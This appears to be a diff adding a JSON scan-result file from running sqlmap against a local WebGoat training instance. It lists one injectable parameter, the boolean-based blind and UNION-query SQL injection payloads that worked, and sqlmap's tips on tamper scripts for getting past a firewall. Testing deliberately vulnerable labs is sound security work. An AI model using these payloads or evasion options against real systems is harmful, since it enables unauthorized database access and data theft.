@@ -1,0 +1,39 @@
+{
+  "tool": "sqlmap_check",
+  "url": "http://localhost:8080",
+  "endpoints_found": 2,
+  "discovery": "known",
+  "vulnerable_endpoints": [
+    "/WebGoat/SqlInjection/assignment5a (parameter account)"
+  ],
+  "status": "completed",
+  "vulnerable": true,
+  "app_profile": "webgoat",
+  "risk_level": "critical",
+  "endpoints_tested": 2,
+  "test_results": [
+    {
+      "url": "http://localhost:8080/WebGoat/SqlInjection/assignment5a",
+      "param": "account",
+      "method": "POST",
+      "status": "completed",
+      "vulnerable": true,
+      "verdict_line": "sqlmap identified the following injection point(s) with a total of 11378 HTTP(s) requests:",
+      "payloads": [
+        "Type: boolean-based blind",
+        "Payload: account=Smith' AND 2528=2528 AND 'cUEX'='cUEX&operator=&injection=",
+        "Type: UNION query",
+        "Payload: account=Smith' UNION ALL SELECT NULL,NULL,NULL,CHAR(113)||CHAR(112)||CHAR(106)||CHAR(106)||CHAR(113)||CHAR(106)||CHAR(77)||CHAR(99)||CHAR(68)||CHAR(107)||CHAR(112)||CHAR(75)||CHAR(104)||CHAR(72)||CHAR(70)||CHAR(117)||CHAR(85)||CHAR(99)||CHAR(121)||CHAR(118)||CHAR(115)||CHAR(109)||CHAR(79)||CHAR(88)||CHAR(120)||CHAR(118)||CHAR(65)||CHAR(115)||CHAR(79)||CHAR(122)||CHAR(114)||CHAR(72)||CHAR(102)||CHAR(87)||CHAR(119)||CHAR(78)||CHAR(100)||CHAR(112)||CHAR(107)||CHAR(122)||CHAR(85)||CHAR(122)||CHAR(65)||CHAR(68)||CHAR(106)||CHAR(113)||CHAR(107)||CHAR(98)||CHAR(98)||CHAR(113),NULL,NULL,NULL FROM INFORMATION_SCHEMA.SYSTEM_USERS-- skXU&operator=&injection="
+      ]
+    },
+    {
+      "url": "http://localhost:8080/WebGoat/SqlInjection/assignment5b",
+      "param": "userid",
+      "method": "POST",
+      "status": "completed",
+      "vulnerable": false,
+      "verdict_line": "[01:00:51] [CRITICAL] all tested parameters do not appear to be injectable. Try to increase values for '--level'/'--risk' options if you wish to perform more tests. Rerun without providing the option '--technique'. If you suspect that there is some kind of protection mechanism involved (e.g. WAF) maybe you could try to use option '--tamper' (e.g. '--tamper=space2comment') and/or switch '--random-agent'"
+    }
+  ],
+  "note": "GET query parameters and POST form fields are both tested"
+}
